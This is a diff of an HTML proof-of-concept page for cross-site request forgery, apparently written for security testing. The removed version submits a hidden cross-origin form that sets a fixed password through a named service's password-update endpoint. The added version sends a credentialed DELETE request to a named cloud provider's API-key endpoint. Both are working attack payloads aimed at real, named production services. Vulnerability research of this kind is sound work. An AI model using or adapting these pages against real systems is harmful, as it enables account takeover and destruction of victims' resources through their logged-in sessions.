@@ -2,105 +2,48 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Epik CSRF Test</title>
+    <title>Neon - CSRF Security Test</title>
 </head>
 <body>
 
-<h2>Epik UPDATE_PASSWORD POST Request Test</h2>
+    <h2>CSRF Proof of Concept</h2>
 
-<button id="run">Run PoC</button>
-<pre id="status">Ready</pre>
+    <button onclick="executeCSRF()">
+        Execute CSRF Test
+    </button>
 
-<form id="csrfForm"
-      method="POST"
-      enctype="application/x-www-form-urlencoded"
-      style="display:none;">
+    <pre id="output">Waiting...</pre>
 
-    <input type="hidden" name="password-new" value="QWERT12345#qs">
-    <input type="hidden" name="password-confirm" value="QWERT12345#qs">
+    <script>
+        async function executeCSRF() {
 
-</form>
+            const output = document.getElementById("output");
 
-<script>
-"use strict";
+            output.textContent = "Sending cross-origin request...";
 
-const TARGET =
-"https://id.epik.com/auth/realms/epik/login-actions/required-action";
+            try {
 
-const PARAMETERS = [
-    ["session_code", "FRESH_SESSION_CODE"],
-    ["execution", "UPDATE_PASSWORD"],
-    ["client_id", "account-console"],
-    ["tab_id", "FRESH_TAB_ID"],
-    ["client_data", "FRESH_CLIENT_DATA"]
-];
+                const response = await fetch(
+                    "https://console.neon.tech/api/v2/api_keys/3638400",
+                    {
+                        method: "DELETE",
+                        credentials: "include"
+                    }
+                );
 
-const PASSWORD = "QWERT12345#qs";
+                output.textContent =
+                    "HTTP Status: " + response.status + "\n" +
+                    "Response: " + await response.text();
 
-document.getElementById("run").addEventListener("click", function () {
+            } catch (error) {
 
-    const params = new URLSearchParams();
+                output.textContent =
+                    "Request failed or response blocked:\n" +
+                    error.message;
 
-    for (const [key, value] of PARAMETERS) {
-        params.append(key, value);
-    }
-
-    const requestURL = TARGET + "?" + params.toString();
-
-    // Validate all 5 query parameters
-    const generated = new URL(requestURL);
-
-    const missing = PARAMETERS.filter(([key, value]) =>
-        generated.searchParams.get(key) !== value
-    );
-
-    if (missing.length > 0 ||
-        generated.searchParams.size !== 5) {
-
-        document.getElementById("status").textContent =
-            "Query validation failed: " + JSON.stringify(missing);
-
-        return;
-    }
-
-    // Validate POST body parameters
-    const form = document.getElementById("csrfForm");
-
-    const body = new FormData(form);
-
-    const expected = [
-        ["password-new", PASSWORD],
-        ["password-confirm", PASSWORD]
-    ];
-
-    const invalidBody = expected.filter(([key, value]) =>
-        body.get(key) !== value
-    );
-
-    if (invalidBody.length > 0 || body.entries().next().done) {
-
-        document.getElementById("status").textContent =
-            "POST body validation failed.";
-
-        return;
-    }
-
-    document.getElementById("status").textContent =
-        "All 5 query parameters validated.\n" +
-        "Both POST body parameters validated.\n\n" +
-        "Target: " + requestURL +
-        "\n\nSubmitting POST request...";
-
-    console.log("POST Target:", requestURL);
-    console.log("POST Body:", [...body.entries()]);
-
-    // Submit the cross-origin POST request
-    form.action = requestURL;
-    form.submit();
-
-});
-</script>
+            }
+        }
+    </script>
 
 </body>
 </html>
